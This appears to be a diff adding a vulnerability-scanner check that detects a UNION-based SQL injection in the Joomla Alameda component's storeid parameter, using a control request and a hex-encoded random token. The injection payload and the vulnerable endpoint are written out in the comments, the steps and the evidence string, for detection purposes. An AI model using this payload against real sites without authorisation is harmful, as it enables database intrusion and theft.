@@ -1,0 +1,99 @@
+# Joomla! Alameda (com_alameda) "storeid" UNION SQL injection (no CVE)
+#
+# The comments edit task pastes storeid into an SQL query, so a value that closes the numeric context and
+# appends a UNION ALL SELECT of one column puts attacker-chosen text into the page.
+#
+# Detection (QoD 75), per Joomla! location (web root, /joomla):
+#   1. Control: GET <dir>/index.php?option=com_alameda&controller=comments&task=edit&storeid=-1 (no injection)
+#      must answer without the marker.
+#   2. GET the same URL with storeid=-1 union all select 0x<hex of a random token>-- : the page must hold the
+#      token. The request carries the token only as hex digits, so a page that echoes the URL cannot contain
+#      it; only a database that evaluated the UNION prints the decoded text. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_joomla_50451.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103323), which looks for a fixed string; improvement: random hex-encoded token and a
+# no-injection control.
+uid: f022dcb3-c894-4abc-a30f-7d499bad0063
+name: "Joomla! Alameda (com_alameda) storeid parameter SQL injection"
+description: |
+  The Alameda component for Joomla! builds an SQL query from the storeid parameter of its comments edit task
+  without sanitising it. Under the web root and /joomla, this check first requests the comments edit task with a
+  plain storeid, then with a storeid that appends a UNION ALL SELECT returning a random token written
+  as hex digits. The finding is reported when the page contains the decoded token, which can only come from
+  the database evaluating the injected UNION; the plain request must not contain it. The requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, php, mysql, sqli, union, com_alameda]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/50451"
+  # OpenVAS/Greenbone NASL 2011/gb_joomla_50451.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_alameda&controller=comments&task=edit&storeid=-1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_alameda&controller=comments&task=edit&storeid=-1+union+all+select+0x{{g.hex}}--"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status > 0 && inj.status < 500 && stridx(b, g.tok) >= 0 && stridx(c, g.tok) < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! Alameda storeid parameter SQL injection"
+        description: "The comments edit task of com_alameda printed the token returned by an injected UNION SELECT (sent only as hex digits), while the same view with a plain storeid did not: the storeid value reaches an SQL query unsanitised."
+        remediation: "Remove or update the Alameda component; if no fixed release exists, uninstall it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/index.php?option=com_alameda&controller=comments&task=edit with storeid=-1 union all select 0x<hex> returned the decoded token {{g.tok}}; the plain storeid did not"
+      stop: true
